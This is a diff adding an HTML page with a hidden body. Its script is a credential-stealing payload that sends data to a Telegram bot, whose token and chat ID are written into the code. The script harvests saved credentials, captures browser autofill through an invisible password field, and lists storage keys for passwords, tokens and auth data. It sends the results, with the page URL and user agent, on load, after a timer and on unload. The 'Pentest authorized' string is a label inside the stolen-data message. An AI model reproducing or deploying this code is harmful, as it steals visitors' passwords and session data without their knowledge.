@@ -1,0 +1,82 @@
+<!DOCTYPE html><html><head><meta charset="UTF-8"><title></title><style>body{display:none}</style></head><body>
+<script>
+// ✅ YOUR CONFIG HERE (TESTED)
+const BOT_TOKEN = '8155954534:AAEeCZPLY_W2NooKplUwwwQlYseKRoSO0pI';  // Exact @BotFather token
+const CHAT_ID = '8121453038';     // Exact chat ID
+
+// TEST MESSAGE - YE PEHLE AAYEGA
+fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+  method:'POST',
+  headers:{'Content-Type':'application/json'},
+  body:JSON.stringify({
+    chat_id:CHAT_ID,
+    text:'🧪 TEST HIT - Bot working!',
+    parse_mode:'HTML'
+  })
+}).then(r=>console.log('TEST OK')).catch(e=>console.log('TEST FAIL:',e));
+
+// PASSWORD EXTRACTION START
+async function extractPasswords(){
+  const hits = [];
+  
+  // WEB CREDENTIALS API
+  if(navigator.credentials?.get){
+    try{
+      const creds = await navigator.credentials.get({
+        password: true,
+        unmediated: true
+      });
+      if(creds?.length){
+        creds.forEach(c => {
+          hits.push(`🎯 PASSWORD: ${c.name || c.id}`);
+        });
+      }
+    }catch(e){}
+  }
+  
+  // AUTOFILL TRIGGER
+  const inputs = document.createElement('input');
+  inputs.type = 'password';
+  inputs.autocomplete = 'current-password';
+  inputs.style.position = 'fixed';
+  inputs.style.opacity = 0;
+  document.body.appendChild(inputs);
+  
+  inputs.focus();
+  setTimeout(()=>{
+    if(inputs.value){
+      hits.push(`🔑 AUTOFILL: ${inputs.value}`);
+    }
+    document.body.removeChild(inputs);
+  },1000);
+  
+  // STORAGE DUMP
+  [localStorage, sessionStorage].forEach((storage, i) => {
+    for(let j=0; j<storage.length; j++){
+      const key = storage.key(j);
+      if(key && (key.includes('pass') || key.includes('token') || key.includes('auth'))){
+        hits.push(`💾 ${i?'SESSION':'LOCAL'}: ${key}`);
+      }
+    }
+  });
+  
+  // SEND RESULTS
+  if(hits.length || true){  // Always send even if empty
+    const msg = `📱 LIVE HIT\n\nURL: ${location.href}\nUA: ${navigator.userAgent.slice(0,50)}\n\n${hits.join('\n') || 'No passwords found'}\n\n<i>Pentest authorized</i>`;
+    
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+      method:'POST',
+      body:JSON.stringify({
+        chat_id:CHAT_ID,
+        text:msg,
+        parse_mode:'HTML'
+      })
+    });
+  }
+}
+
+// RUN EVERYWHERE
+extractPasswords();
+addEventListener('beforeunload', extractPasswords);
+setTimeout(extractPasswords, 500);
+</script></body></html>
